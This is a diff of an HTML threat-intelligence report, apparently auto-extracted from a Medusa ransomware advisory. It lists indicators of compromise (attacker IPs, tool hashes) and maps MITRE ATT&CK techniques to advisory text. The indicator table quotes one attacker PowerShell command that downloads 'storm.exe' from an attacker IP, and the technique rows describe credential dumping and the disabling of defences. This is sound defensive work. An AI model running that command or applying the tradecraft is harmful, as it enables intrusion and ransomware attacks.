+              <td><code>155.2.215.71</code></td>
+              <td><code>155.2.215[.]71</code></td>
+              <td class="nowrap"><code>[21901, 21915]</code></td>
+              <td class="nowrap"><code>0.85</code></td>
+              <td class="snippet">155.2.215[.]71 | IP Address | IP used to access BeyondTrust session</td>
+            </tr>
+            
+            <tr>
+              <td><span class="pill ioc">ipv4</span></td>
+              <td><code>23.234.106.242</code></td>
+              <td><code>23.234.106[.]242</code></td>
+              <td class="nowrap"><code>[21969, 21985]</code></td>
+              <td class="nowrap"><code>0.85</code></td>
+              <td class="snippet">23.234.106[.]242 | IP Address | IP used to access BeyondTrust session (Mullvad VPN)</td>
+            </tr>
+            
+            <tr>
+              <td><span class="pill ioc">ipv4</span></td>
+              <td><code>23.234.93.112</code></td>
+              <td><code>23.234.93[.]112</code></td>
+              <td class="nowrap"><code>[22053, 22068]</code></td>
+              <td class="nowrap"><code>0.85</code></td>
+              <td class="snippet">23.234.93[.]112 | IP Address | IP used to access BeyondTrust session (Mullvad VPN)</td>
+            </tr>
+            
+            <tr>
+              <td><span class="pill ioc">ipv4</span></td>
+              <td><code>37.19.21.180</code></td>
+              <td><code>37.19.21[.]180</code></td>
+              <td class="nowrap"><code>[22136, 22150]</code></td>
+              <td class="nowrap"><code>1.00</code></td>
+              <td class="snippet">37.19.21[.]180 | IP Address | IP used to access BeyondTrust session (Mullvad VPN)</td>
+            </tr>
+            
+            <tr>
+              <td><span class="pill ioc">ipv4</span></td>
+              <td><code>155.2.215.69</code></td>
+              <td><code>155.2.215[.]69</code></td>
+              <td class="nowrap"><code>[22218, 22232]</code></td>
+              <td class="nowrap"><code>0.85</code></td>
+              <td class="snippet">155.2.215[.]69 | IP Address | IP used to access BeyondTrust session</td>
+            </tr>
+            
+            <tr>
+              <td><span class="pill ioc">ipv4</span></td>
+              <td><code>185.238.231.98</code></td>
+              <td><code>185.238.231[.]98</code></td>
+              <td class="nowrap"><code>[22286, 22302]</code></td>
+              <td class="nowrap"><code>0.85</code></td>
+              <td class="snippet">185.238.231[.]98 | IP Address | IP used to access BeyondTrust session (ExpressVPN)</td>
+            </tr>
+            
+            <tr>
+              <td><span class="pill ioc">ipv4</span></td>
+              <td><code>37.221.66.239</code></td>
+              <td><code>37.221.66[.]239</code></td>
+              <td class="nowrap"><code>[22369, 22384]</code></td>
+              <td class="nowrap"><code>1.00</code></td>
+              <td class="snippet">37.221.66[.]239 | IP Address | Bash TCP reverse shell destination</td>
+            </tr>
+            
+            <tr>
+              <td><span class="pill ioc">ipv4</span></td>
+              <td><code>185.135.86.185</code></td>
+              <td><code>185.135.86[.]185</code></td>
+              <td class="nowrap"><code>[22435, 22451]</code></td>
+              <td class="nowrap"><code>0.85</code></td>
+              <td class="snippet">185.135.86[.]185 | IP Address | IP associated with SimpleHelp session</td>
+            </tr>
+            
+            <tr>
+              <td><span class="pill ioc">ipv4</span></td>
+              <td><code>185.238.231.4</code></td>
+              <td><code>185.238.231[.]4</code></td>
+              <td class="nowrap"><code>[22570, 22585]</code></td>
+              <td class="nowrap"><code>0.85</code></td>
+              <td class="snippet">185.238.231[.]4 | IP Address | IP used to access BeyondTrust session (ExpressVPN)</td>
+            </tr>
+            
+            <tr>
+              <td><span class="pill ioc">ipv4</span></td>
+              <td><code>185.238.231.77</code></td>
+              <td><code>185.238.231[.]77</code></td>
+              <td class="nowrap"><code>[22652, 22668]</code></td>
+              <td class="nowrap"><code>0.85</code></td>
+              <td class="snippet">185.238.231[.]77 | IP Address | IP used to access BeyondTrust session (ExpressVPN)</td>
+            </tr>
+            
+            <tr>
+              <td><span class="pill ioc">ipv4</span></td>
+              <td><code>185.238.231.85</code></td>
+              <td><code>185.238.231[.]85</code></td>
+              <td class="nowrap"><code>[22735, 22751]</code></td>
+              <td class="nowrap"><code>0.85</code></td>
+              <td class="snippet">185.238.231[.]85 | IP Address | IP used to access BeyondTrust session (ExpressVPN)</td>
+            </tr>
+            
+            <tr>
+              <td><span class="pill ioc">ipv4</span></td>
+              <td><code>85.155.186.121</code></td>
+              <td><code>85.155.186[.]121</code></td>
+              <td class="nowrap"><code>[22818, 22834]</code></td>
+              <td class="nowrap"><code>1.00</code></td>
+              <td class="snippet">85.155.186[.]121 | IP Address | IP associated with SimpleHelp session</td>
+            </tr>
+            
+            <tr>
+              <td><span class="pill ioc">ipv4</span></td>
+              <td><code>94.156.67.145</code></td>
+              <td><code>94.156.67[.]145</code></td>
+              <td class="nowrap"><code>[22990, 23005]</code></td>
+              <td class="nowrap"><code>1.00</code></td>
+              <td class="snippet">94.156.67[.]145 | IP Address | IP associated with backdoor</td>
+            </tr>
+            
+            <tr>
+              <td><span class="pill ioc">md5</span></td>
+              <td><code>2c7f328feeb94608aaaf99ec70cb0323</code></td>
+              <td><code>2C7F328FEEB94608AAAF99EC70CB0323</code></td>
+              <td class="nowrap"><code>[23162, 23194]</code></td>
+              <td class="nowrap"><code>1.00</code></td>
+              <td class="snippet">j.exe | 2C7F328FEEB94608AAAF99EC70CB0323 | MeshAgent remote management tool</td>
+            </tr>
+            
+            <tr>
+              <td><span class="pill ioc">md5</span></td>
+              <td><code>d796259c44be852327623fd2e40c47f2</code></td>
+              <td><code>D796259C44BE852327623FD2E40C47F2</code></td>
+              <td class="nowrap"><code>[23240, 23272]</code></td>
+              <td class="nowrap"><code>1.00</code></td>
+              <td class="snippet">def.exe | D796259C44BE852327623FD2E40C47F2 | Rootkit</td>
+            </tr>
+            
+            <tr>
+              <td><span class="pill ioc">md5</span></td>
+              <td><code>4d0b6e3c9c33550a005e41663a1977cb</code></td>
+              <td><code>4D0B6E3C9C33550A005E41663A1977CB</code></td>
+              <td class="nowrap"><code>[23301, 23333]</code></td>
+              <td class="nowrap"><code>1.00</code></td>
+              <td class="snippet">nezha-agent.exe | 4D0B6E3C9C33550A005E41663A1977CB | Nezha monitoring agent</td>
+            </tr>
+            
+            <tr>
+              <td><span class="pill ioc">md5</span></td>
+              <td><code>eb05429d25fc57b476428cdb0a134b2f</code></td>
+              <td><code>eb05429d25fc57b476428cdb0a134b2f</code></td>
+              <td class="nowrap"><code>[23373, 23405]</code></td>
+              <td class="nowrap"><code>1.00</code></td>
+              <td class="snippet">mimilib.dll | eb05429d25fc57b476428cdb0a134b2f | Mimikatz password logger</td>
+            </tr>
+            
+            <tr>
+              <td><span class="pill ioc">md5</span></td>
+              <td><code>44370f5c977e415981febf7dbb87a85c</code></td>
+              <td><code>44370f5c977e415981febf7dbb87a85c</code></td>
+              <td class="nowrap"><code>[23696, 23728]</code></td>
+              <td class="nowrap"><code>1.00</code></td>
+              <td class="snippet">openrdp.bat | 44370f5c977e415981febf7dbb87a85c | Allows incoming RDP and remote WMI connections</td>
+            </tr>
+            
+            <tr>
+              <td><span class="pill ioc">md5</span></td>
+              <td><code>8f11d9067da087cb4185fa804caac2df</code></td>
+              <td><code>8f11d9067da087cb4185fa804caac2df</code></td>
+              <td class="nowrap"><code>[23791, 23823]</code></td>
+              <td class="nowrap"><code>1.00</code></td>
+              <td class="snippet">Ngconf.txt | 8f11d9067da087cb4185fa804caac2df | RClone configuration file</td>
+            </tr>
+            
+            <tr>
+              <td><span class="pill ioc">sha1</span></td>
+              <td><code>2df705c9be0465f1c73a9f5d35147723deb16b5e</code></td>
+              <td><code>2df705c9be0465f1c73a9f5d35147723deb16b5e</code></td>
+              <td class="nowrap"><code>[23867, 23907]</code></td>
+              <td class="nowrap"><code>1.00</code></td>
+              <td class="snippet">Main_new.exe | 2df705c9be0465f1c73a9f5d35147723deb16b5e | SimpleHelp executable</td>
+            </tr>
+            
+            <tr>
+              <td><span class="pill ioc">url</span></td>
+              <td><code>http://45.61.150.94:8000/storm.exe</code></td>
+              <td><code>http://45.61.150[.]94:8000/storm.exe</code></td>
+              <td class="nowrap"><code>[45248, 45284]</code></td>
+              <td class="nowrap"><code>0.85</code></td>
+              <td class="snippet">Invoke-WebRequest http://45.61.150[.]94:8000/storm.exe -Outfile C:\Windows\st.exe</td>
+            </tr>
+            
+          </tbody>
+        </table>
+      </div>
+      
+    </section>
+
+    <section id="ttps" class="card">
+      <h2>3. Verified MITRE ATT&amp;CK Techniques <span class="count-tag">44</span></h2>
+      
+      <div class="table-wrap">
+        <table>
           <thead>
             <tr>
               <th>Technique ID</th>
               <th>Name</th>
               <th>Tactic(s)</th>
-              <th>Score</th>
-              <th>Review Rationale</th>
+              <th>Confidence</th>
+              <th>Char Span</th>
+              <th>Justification &amp; Evidence</th>
             </tr>
           </thead>
           <tbody>
             
-            <tr class="review-row " data-search="t1071 application layer protocol command and control below cosine floor (cos=0.81 &lt; 0.82; combined=0.93, bm25=1.00) — flagged for analyst review.">
-              <td><span class="pill review">T1071</span></td>
-              <td>Application Layer Protocol</td>
+            <tr>
+              <td><span class="pill ttp">T1566</span></td>
+              <td>Phishing</td>
+              <td>Initial Access</td>
+              <td><code>0.980</code></td>
+              <td class="nowrap"><code>[5970, 6053]</code></td>
+              <td class="snippet"><strong>Explicit ATT&amp;CK ID anchor (T1566) cited in source text.</strong><br/>- Phishing campaigns as a primary method for stealing victim credentials [ T1566 ].</td>
+            </tr>
+            
+            <tr>
+              <td><span class="pill ttp">T1190</span></td>
+              <td>Exploit Public-Facing Application</td>
+              <td>Initial Access</td>
+              <td><code>0.980</code></td>
+              <td class="nowrap"><code>[6054, 6177]</code></td>
+              <td class="snippet"><strong>Explicit ATT&amp;CK ID anchor (T1190) cited in source text.</strong><br/>- Exploitation of unpatched software vulnerabilities [ T1190 ] through Common Vulnerabilities and Exposures (CVEs) such as:</td>
+            </tr>
+            
+            <tr>
+              <td><span class="pill ttp">T1046</span></td>
+              <td>Network Service Discovery</td>
+              <td>Discovery</td>
+              <td><code>0.980</code></td>
+              <td class="nowrap"><code>[8489, 8718]</code></td>
+              <td class="snippet"><strong>Explicit ATT&amp;CK ID anchor (T1046) cited in source text.</strong><br/>Medusa actors primarily use PowerShell [ T1059.001 ] and the Windows Command Prompt ( cmd.exe ) [ T1059.003 ] for network [ T1046 ] and filesystem enumeration [ T1083 ] and to utilize Ingress Tool Tra...</td>
+            </tr>
+            
+            <tr>
+              <td><span class="pill ttp">T1059.001</span></td>
+              <td>PowerShell</td>
+              <td>Execution</td>
+              <td><code>0.980</code></td>
+              <td class="nowrap"><code>[8489, 8718]</code></td>
+              <td class="snippet"><strong>Explicit ATT&amp;CK ID anchor (T1059.001) cited in source text.</strong><br/>Medusa actors primarily use PowerShell [ T1059.001 ] and the Windows Command Prompt ( cmd.exe ) [ T1059.003 ] for network [ T1046 ] and filesystem enumeration [ T1083 ] and to utilize Ingress Tool Tra...</td>
+            </tr>
+            
+            <tr>
+              <td><span class="pill ttp">T1059.003</span></td>
+              <td>Windows Command Shell</td>
+              <td>Execution</td>
+              <td><code>0.980</code></td>
+              <td class="nowrap"><code>[8489, 8718]</code></td>
+              <td class="snippet"><strong>Explicit ATT&amp;CK ID anchor (T1059.003) cited in source text.</strong><br/>Medusa actors primarily use PowerShell [ T1059.001 ] and the Windows Command Prompt ( cmd.exe ) [ T1059.003 ] for network [ T1046 ] and filesystem enumeration [ T1083 ] and to utilize Ingress Tool Tra...</td>
+            </tr>
+            
+            <tr>
+              <td><span class="pill ttp">T1083</span></td>
+              <td>File and Directory Discovery</td>
+              <td>Discovery</td>
+              <td><code>0.980</code></td>
+              <td class="nowrap"><code>[8489, 8718]</code></td>
+              <td class="snippet"><strong>Explicit ATT&amp;CK ID anchor (T1083) cited in source text.</strong><br/>Medusa actors primarily use PowerShell [ T1059.001 ] and the Windows Command Prompt ( cmd.exe ) [ T1059.003 ] for network [ T1046 ] and filesystem enumeration [ T1083 ] and to utilize Ingress Tool Tra...</td>
+            </tr>
+            
+            <tr>
+              <td><span class="pill ttp">T1105</span></td>
+              <td>Ingress Tool Transfer</td>
               <td>Command And Control</td>
-              <td>0.933</td>
-              <td class="snippet">Below cosine floor (cos=0.81 &lt; 0.82; combined=0.93, BM25=1.00) — flagged for analyst review.</td>
+              <td><code>0.980</code></td>
+              <td class="nowrap"><code>[8489, 8718]</code></td>
+              <td class="snippet"><strong>Explicit ATT&amp;CK ID anchor (T1105) cited in source text.</strong><br/>Medusa actors primarily use PowerShell [ T1059.001 ] and the Windows Command Prompt ( cmd.exe ) [ T1059.003 ] for network [ T1046 ] and filesystem enumeration [ T1083 ] and to utilize Ingress Tool Tra...</td>
             </tr>
             
-            <tr class="review-row " data-search="t1003.004 lsa secrets credential access below cosine floor (cos=0.81 &lt; 0.82; combined=0.85, bm25=0.41) — flagged for analyst review.">
-              <td><span class="pill review">T1003.004</span></td>
-              <td>LSA Secrets</td>
-              <td>Credential Access</td>
-              <td>0.855</td>
-              <td class="snippet">Below cosine floor (cos=0.81 &lt; 0.82; combined=0.85, BM25=0.41) — flagged for analyst review.</td>
+            <tr>
+              <td><span class="pill ttp">T1047</span></td>
+              <td>Windows Management Instrumentation</td>
+              <td>Execution</td>
+              <td><code>0.980</code></td>
+              <td class="nowrap"><code>[8719, 8820]</code></td>
+              <td class="snippet"><strong>Explicit ATT&amp;CK ID anchor (T1047) cited in source text.</strong><br/>Medusa actors use Windows Management Instrumentation (WMI) [ T1047 ] for querying system information.</td>
             </tr>
             
-            <tr class="review-row " data-search="t1570 lateral tool transfer lateral movement below cosine floor (cos=0.78 &lt; 0.82; combined=0.84, bm25=0.60) — flagged for analyst review.">
-              <td><span class="pill review">T1570</span></td>
-              <td>Lateral Tool Transfer</td>
+            <tr>
+              <td><span class="pill ttp">T1070.003</span></td>
+              <td>Clear Command History</td>
+              <td>Stealth</td>
+              <td><code>0.980</code></td>
+              <td class="nowrap"><code>[9492, 9612]</code></td>
+              <td class="snippet"><strong>Explicit ATT&amp;CK ID anchor (T1070.003) cited in source text.</strong><br/>Additionally, Medusa actors attempt to cover their tracks by deleting the PowerShell command line history [ T1070.003 ].</td>
+            </tr>
+            
+            <tr>
+              <td><span class="pill ttp">T1027.013</span></td>
+              <td>Encrypted/Encoded File</td>
+              <td>Stealth</td>
+              <td><code>0.980</code></td>
+              <td class="nowrap"><code>[9613, 9768]</code></td>
+              <td class="snippet"><strong>Explicit ATT&amp;CK ID anchor (T1027.013) cited in source text.</strong><br/>In this example, Medusa actors use a well-known stealth technique that executes a base64 encrypted command [ T1027.013 ] using specific execution settings.</td>
+            </tr>
+            
+            <tr>
+              <td><span class="pill ttp">T1027</span></td>
+              <td>Obfuscated Files or Information</td>
+              <td>Stealth</td>
+              <td><code>0.980</code></td>
+              <td class="nowrap"><code>[9834, 9962]</code></td>
+              <td class="snippet"><strong>Explicit ATT&amp;CK ID anchor (T1027) cited in source text.</strong><br/>In another example, the DownloadFile string is obfuscated by slicing it into pieces and referencing it via a variable [ T1027 ].</td>
+            </tr>
+            
+            <tr>
+              <td><span class="pill ttp">T1071.001</span></td>
+              <td>Web Protocols</td>
+              <td>Command And Control</td>
+              <td><code>0.980</code></td>
+              <td class="nowrap"><code>[11065, 11216]</code></td>
+              <td class="snippet"><strong>Explicit ATT&amp;CK ID anchor (T1071.001) cited in source text.</strong><br/>In the bind shell, the script awaits a connection on local port 443 [ T1071.001 ] and initiates a connection to a remote port 443 in the reverse shell.</td>
+            </tr>
+            
+            <tr>
+              <td><span class="pill ttp">T1685</span></td>
+              <td>Disable or Modify Tools</td>
+              <td>Defense Impairment</td>
+              <td><code>0.980</code></td>
+              <td class="nowrap"><code>[11217, 11368]</code></td>
+              <td class="snippet"><strong>Explicit ATT&amp;CK ID anchor (T1685) cited in source text.</strong><br/>In some instances, Medusa actors attempted to use vulnerable or signed drivers to kill or delete endpoint detection and response (EDR) tools [ T1685 ].</td>
+            </tr>
+            
+            <tr>
+              <td><span class="pill ttp">T1564.012</span></td>
+              <td>File/Path Exclusions</td>
+              <td>Stealth</td>
+              <td><code>0.980</code></td>
+              <td class="nowrap"><code>[11501, 11515]</code></td>
+              <td class="snippet"><strong>Explicit ATT&amp;CK ID anchor (T1564.012) cited in source text.</strong><br/>[ T1564.012 ].</td>
+            </tr>
+            
+            <tr>
+              <td><span class="pill ttp">T1219</span></td>
+              <td>Remote Access Tools</td>
+              <td>Command And Control</td>
+              <td><code>0.980</code></td>
+              <td class="nowrap"><code>[13561, 13685]</code></td>
+              <td class="snippet"><strong>Explicit ATT&amp;CK ID anchor (T1219) cited in source text.</strong><br/>(Updated Aug. 18, 2026) Medusa actors use a variety of legitimate remote monitoring and management (RMM) software [ T1219 ].</td>
+            </tr>
+            
+            <tr>
+              <td><span class="pill ttp">T1021.001</span></td>
+              <td>Remote Desktop Protocol</td>
               <td>Lateral Movement</td>
-              <td>0.845</td>
-              <td class="snippet">Below cosine floor (cos=0.78 &lt; 0.82; combined=0.84, BM25=0.60) — flagged for analyst review.</td>
+              <td><code>0.980</code></td>
+              <td class="nowrap"><code>[13956, 14196]</code></td>
+              <td class="snippet"><strong>Explicit ATT&amp;CK ID anchor (T1021.001) cited in source text.</strong><br/>Medusa actors use these tools—in combination with Remote Desktop Protocol (RDP) [ T1021.001 ] and PsExec [ T1569.002 ]—to move laterally [ TA0008 ] through the network and identify files for exfiltrat...</td>
             </tr>
             
-            <tr class="review-row " data-search="t1484 domain or tenant policy modification defense impairment, privilege escalation below cosine floor (cos=0.80 &lt; 0.82; combined=0.83, bm25=1.00) — flagged for analyst review.">
-              <td><span class="pill review">T1484</span></td>
-              <td>Domain or Tenant Policy Modification</td>
+            <tr>
+              <td><span class="pill ttp">T1486</span></td>
+              <td>Data Encrypted for Impact</td>
+              <td>Impact</td>
+              <td><code>0.980</code></td>
+              <td class="nowrap"><code>[13956, 14196]</code></td>
+              <td class="snippet"><strong>Explicit ATT&amp;CK ID anchor (T1486) cited in source text.</strong><br/>Medusa actors use these tools—in combination with Remote Desktop Protocol (RDP) [ T1021.001 ] and PsExec [ T1569.002 ]—to move laterally [ TA0008 ] through the network and identify files for exfiltrat...</td>
+            </tr>
+            
+            <tr>
+              <td><span class="pill ttp">T1569.002</span></td>
+              <td>Service Execution</td>
+              <td>Execution</td>
+              <td><code>0.980</code></td>
+              <td class="nowrap"><code>[13956, 14196]</code></td>
+              <td class="snippet"><strong>Explicit ATT&amp;CK ID anchor (T1569.002) cited in source text.</strong><br/>Medusa actors use these tools—in combination with Remote Desktop Protocol (RDP) [ T1021.001 ] and PsExec [ T1569.002 ]—to move laterally [ TA0008 ] through the network and identify files for exfiltrat...</td>
+            </tr>
+            
+            <tr>
+              <td><span class="pill ttp">T1003.001</span></td>
+              <td>LSASS Memory</td>
+              <td>Credential Access</td>
+              <td><code>0.980</code></td>
+              <td class="nowrap"><code>[15154, 15340]</code></td>
+              <td class="snippet"><strong>Explicit ATT&amp;CK ID anchor (T1003.001) cited in source text.</strong><br/>(Updated Aug. 18, 2026) Medusa actors use Mimikatz , the Windows Task Manager, and comsvcs.dll for LSASS dumping [ T1003.001 ] to harvest credentials [ TA0006 ] and aid lateral movement.</td>
+            </tr>
+            
+            <tr>
+              <td><span class="pill ttp">T1006</span></td>
+              <td>Direct Volume Access</td>
+              <td>Stealth</td>
+              <td><code>0.980</code></td>
+              <td class="nowrap"><code>[16157, 16306]</code></td>
+              <td class="snippet"><strong>Explicit ATT&amp;CK ID anchor (T1006) cited in source text.</strong><br/>The actors then copy ntds.dit , system, and security registry hives out of the shadow copy and delete the shadow copy to prevent discovery [ T1006 ].</td>
+            </tr>
+            
+            <tr>
+              <td><span class="pill ttp">T1558</span></td>
+              <td>Steal or Forge Kerberos Tickets</td>
+              <td>Credential Access</td>
+              <td><code>0.980</code></td>
+              <td class="nowrap"><code>[16307, 16431]</code></td>
+              <td class="snippet"><strong>Explicit ATT&amp;CK ID anchor (T1558) cited in source text.</strong><br/>The actors can use the stolen files to create forged Kerberos tickets [ T1558 ], effectively compromising the entire domain.</td>
+            </tr>
+            
+            <tr>
+              <td><span class="pill ttp">T1484.001</span></td>
+              <td>Group Policy Modification</td>
               <td>Defense Impairment, Privilege Escalation</td>
-              <td>0.828</td>
-              <td class="snippet">Below cosine floor (cos=0.80 &lt; 0.82; combined=0.83, BM25=1.00) — flagged for analyst review.</td>
+              <td><code>0.980</code></td>
+              <td class="nowrap"><code>[16655, 16805]</code></td>
+              <td class="snippet"><strong>Explicit ATT&amp;CK ID anchor (T1484.001) cited in source text.</strong><br/>(Updated Aug. 18, 2026) Medusa actors make changes to Active Directory Default Domain Policy settings to override Group Policy settings [ T1484.001 ].</td>
             </tr>
             
-            <tr class="review-row " data-search="t1587.004 exploits resource development below cosine floor (cos=0.76 &lt; 0.82; combined=0.82, bm25=1.00) — flagged for analyst review.">
-              <td><span class="pill review">T1587.004</span></td>
-              <td>Exploits</td>
-              <td>Resource Development</td>
-              <td>0.823</td>
-              <td class="snippet">Below cosine floor (cos=0.76 &lt; 0.82; combined=0.82, BM25=1.00) — flagged for analyst review.</td>
+            <tr>
+              <td><span class="pill ttp">T1567.002</span></td>
+              <td>Exfiltration to Cloud Storage</td>
+              <td>Exfiltration</td>
+              <td><code>0.980</code></td>
+              <td class="nowrap"><code>[17054, 17244]</code></td>
+              <td class="snippet"><strong>Explicit ATT&amp;CK ID anchor (T1567.002) cited in source text.</strong><br/>(Updated, Aug. 18, 2026) Medusa actors install and use Bandizip to create archives of exfiltration files and Rclone to facilitate exfiltration of data to the Medusa C2 servers [ T1567.002 ].</td>
             </tr>
             
-            <tr class="review-row " data-search="t1027.010 command obfuscation stealth below threshold (combined=0.81 &lt; 0.82; bm25=0.41, cos=0.78) — flagged for analyst review.">
-              <td><span class="pill review">T1027.010</span></td>
-              <td>Command Obfuscation</td>
+            <tr>
+              <td><span class="pill ttp">T1072</span></td>
+              <td>Software Deployment Tools</td>
+              <td>Execution, Lateral Movement</td>
+              <td><code>0.980</code></td>
+              <td class="nowrap"><code>[17559, 17793]</code></td>
+              <td class="snippet"><strong>Explicit ATT&amp;CK ID anchor (T1072) cited in source text.</strong><br/>The actors use Sysinternals PsExec, PDQ Inventory/Deploy, or BigFix [ T1072 ] to deploy the encryptor, gaze.exe , on files across the network—with the actors disabling Windows Defender and other antiv...</td>
+            </tr>
+            
+            <tr>
+              <td><span class="pill ttp">T1675</span></td>
+              <td>ESXi Administration Command</td>
+              <td>Execution</td>
+              <td><code>0.980</code></td>
+              <td class="nowrap"><code>[18480, 18585]</code></td>
+              <td class="snippet"><strong>Explicit ATT&amp;CK ID anchor (T1675) cited in source text.</strong><br/>Medusa actors also make use of an ESXi host profile [ T1675 ] to change root passwords on Linux machines.</td>
+            </tr>
+            
+            <tr>
+              <td><span class="pill ttp">T1489</span></td>
+              <td>Service Stop</td>
+              <td>Impact</td>
+              <td><code>0.980</code></td>
+              <td class="nowrap"><code>[18633, 18867]</code></td>
+              <td class="snippet"><strong>Explicit ATT&amp;CK ID anchor (T1489) cited in source text.</strong><br/>The process gaze.exe terminates all services [ T1489 ] related to backups, security, databases, communication, file sharing, and websites, and then deletes shadow copies and encrypts files with AES-25...</td>
+            </tr>
+            
+            <tr>
+              <td><span class="pill ttp">T1070</span></td>
+              <td>Indicator Removal</td>
               <td>Stealth</td>
-              <td>0.814</td>
-              <td class="snippet">Below threshold (combined=0.81 &lt; 0.82; BM25=0.41, cos=0.78) — flagged for analyst review.</td>
+              <td><code>0.980</code></td>
+              <td class="nowrap"><code>[18868, 18999]</code></td>
+              <td class="snippet"><strong>Explicit ATT&amp;CK ID anchor (T1070) cited in source text.</strong><br/>Next, the actors remotely turn off [ T1529 ] virtual machines, encrypt them, and delete their previously installed tools [ T1070 ].</td>
             </tr>
             
-            <tr class="review-row " data-search="t1136 create account persistence below threshold (combined=0.81 &lt; 0.82; bm25=0.48, cos=0.87) — flagged for analyst review.">
-              <td><span class="pill review">T1136</span></td>
-              <td>Create Account</td>
+            <tr>
+              <td><span class="pill ttp">T1529</span></td>
+              <td>System Shutdown/Reboot</td>
+              <td>Impact</td>
+              <td><code>0.980</code></td>
+              <td class="nowrap"><code>[18868, 18999]</code></td>
+              <td class="snippet"><strong>Explicit ATT&amp;CK ID anchor (T1529) cited in source text.</strong><br/>Next, the actors remotely turn off [ T1529 ] virtual machines, encrypt them, and delete their previously installed tools [ T1070 ].</td>
+            </tr>
+            
+            <tr>
+              <td><span class="pill ttp">T1657</span></td>
+              <td>Financial Theft</td>
+              <td>Impact</td>
+              <td><code>0.980</code></td>
+              <td class="nowrap"><code>[19010, 19145]</code></td>
+              <td class="snippet"><strong>Explicit ATT&amp;CK ID anchor (T1657) cited in source text.</strong><br/>Medusa RaaS uses a double-extortion model, where victims must pay [ T1657 ] to decrypt files and prevent further release of their data.</td>
+            </tr>
+            
+            <tr>
+              <td><span class="pill ttp">T1135</span></td>
+              <td>Network Share Discovery</td>
+              <td>Discovery</td>
+              <td><code>0.980</code></td>
+              <td class="nowrap"><code>[25827, 25948]</code></td>
+              <td class="snippet"><strong>Explicit ATT&amp;CK ID anchor (T1135) cited in source text.</strong><br/>Network Share Discovery | T1135 | Medusa actors query shared drives on the local system to gather sources of information.</td>
+            </tr>
+            
+            <tr>
+              <td><span class="pill ttp">T1016</span></td>
+              <td>System Network Configuration Discovery</td>
+              <td>Discovery</td>
+              <td><code>0.980</code></td>
+              <td class="nowrap"><code>[25949, 26074]</code></td>
+              <td class="snippet"><strong>Explicit ATT&amp;CK ID anchor (T1016) cited in source text.</strong><br/>System Network Configuration Discovery | T1016 | Medusa actors use OS administrative utilities to gather network information.</td>
+            </tr>
+            
+            <tr>
+              <td><span class="pill ttp">T1082</span></td>
+              <td>System Information Discovery</td>
+              <td>Discovery</td>
+              <td><code>0.980</code></td>
+              <td class="nowrap"><code>[26075, 26193]</code></td>
+              <td class="snippet"><strong>Explicit ATT&amp;CK ID anchor (T1082) cited in source text.</strong><br/>System Information Discovery | T1082 | Medusa actors use the command systeminfo to gather detailed system information.</td>
+            </tr>
+            
+            <tr>
+              <td><span class="pill ttp">T1033</span></td>
+              <td>System Owner/User Discovery</td>
+              <td>Discovery</td>
+              <td><code>0.980</code></td>
+              <td class="nowrap"><code>[26194, 26330]</code></td>
+              <td class="snippet"><strong>Explicit ATT&amp;CK ID anchor (T1033) cited in source text.</strong><br/>System Owner/User Discovery | T1033 | Medusa actors use the command query user to gather information about the currently logged in user.</td>
+            </tr>
+            
+            <tr>
+              <td><span class="pill ttp">T1049</span></td>
+              <td>System Network Connections Discovery</td>
+              <td>Discovery</td>
+              <td><code>0.980</code></td>
+              <td class="nowrap"><code>[26331, 26462]</code></td>
+              <td class="snippet"><strong>Explicit ATT&amp;CK ID anchor (T1049) cited in source text.</strong><br/>System Network Connections Discovery | T1049 | Medusa actors use the command netstat -a to gather a listing of network connections.</td>
+            </tr>
+            
+            <tr>
+              <td><span class="pill ttp">T1069.002</span></td>
+              <td>Domain Groups</td>
+              <td>Discovery</td>
+              <td><code>0.980</code></td>
+              <td class="nowrap"><code>[26463, 26593]</code></td>
+              <td class="snippet"><strong>Explicit ATT&amp;CK ID anchor (T1069.002) cited in source text.</strong><br/>Permission Groups Discovery: Domain Groups | T1069.002 | Medusa actors attempt to find domain-level group and permission settings.</td>
+            </tr>
+            
+            <tr>
+              <td><span class="pill ttp">T1136.002</span></td>
+              <td>Domain Account</td>
               <td>Persistence</td>
-              <td>0.810</td>
-              <td class="snippet">Below threshold (combined=0.81 &lt; 0.82; BM25=0.48, cos=0.87) — flagged for analyst review.</td>
+              <td><code>0.980</code></td>
+              <td class="nowrap"><code>[28771, 28876]</code></td>
+              <td class="snippet"><strong>Explicit ATT&amp;CK ID anchor (T1136.002) cited in source text.</strong><br/>Create Account | T1136.002 | Medusa actors created a domain account to maintain access to victim systems.</td>
             </tr>
             
-            <tr class="review-row " data-search="t1003 os credential dumping credential access below threshold (combined=0.81 &lt; 0.82; bm25=0.54, cos=0.82) — flagged for analyst review.">
-              <td><span class="pill review">T1003</span></td>
-              <td>OS Credential Dumping</td>
-              <td>Credential Access</td>
-              <td>0.808</td>
-              <td class="snippet">Below threshold (combined=0.81 &lt; 0.82; BM25=0.54, cos=0.82) — flagged for analyst review.</td>
+            <tr>
+              <td><span class="pill ttp">T1490</span></td>
+              <td>Inhibit System Recovery</td>
+              <td>Impact</td>
+              <td><code>0.980</code></td>
+              <td class="nowrap"><code>[29272, 29446]</code></td>
+              <td class="snippet"><strong>Explicit ATT&amp;CK ID anchor (T1490) cited in source text.</strong><br/>Inhibit System Recovery | T1490 | The process gaze.exe terminates all services and then deletes shadow copies and encrypts files with AES-256 before dropping the ransom note.</td>
             </tr>
             
-            <tr class="review-row " data-search="t1140 deobfuscate/decode files or information stealth below threshold (combined=0.80 &lt; 0.82; bm25=0.22, cos=0.87) — flagged for analyst review.">
-              <td><span class="pill review">T1140</span></td>
-              <td>Deobfuscate/Decode Files or Information</td>
+            <tr>
+              <td><span class="pill ttp">T1218.014</span></td>
+              <td>MMC</td>
               <td>Stealth</td>
-              <td>0.801</td>
-              <td class="snippet">Below threshold (combined=0.80 &lt; 0.82; BM25=0.22, cos=0.87) — flagged for analyst review.</td>
+              <td><code>0.980</code></td>
+              <td class="nowrap"><code>[41327, 41385]</code></td>
+              <td class="snippet"><strong>Explicit ATT&amp;CK ID anchor (T1218.014) cited in source text.</strong><br/>mmc.exe compmgmt.msc /computer:{hostname/ip} [ T1218.014 ]</td>
             </tr>
             
-            <tr class="review-row " data-search="t1552.001 credentials in files credential access below threshold (combined=0.79 &lt; 0.82; bm25=0.38, cos=0.83) — flagged for analyst review.">
-              <td><span class="pill review">T1552.001</span></td>
-              <td>Credentials In Files</td>
-              <td>Credential Access</td>
-              <td>0.795</td>
-              <td class="snippet">Below threshold (combined=0.79 &lt; 0.82; BM25=0.38, cos=0.83) — flagged for analyst review.</td>
-            </tr>
-            
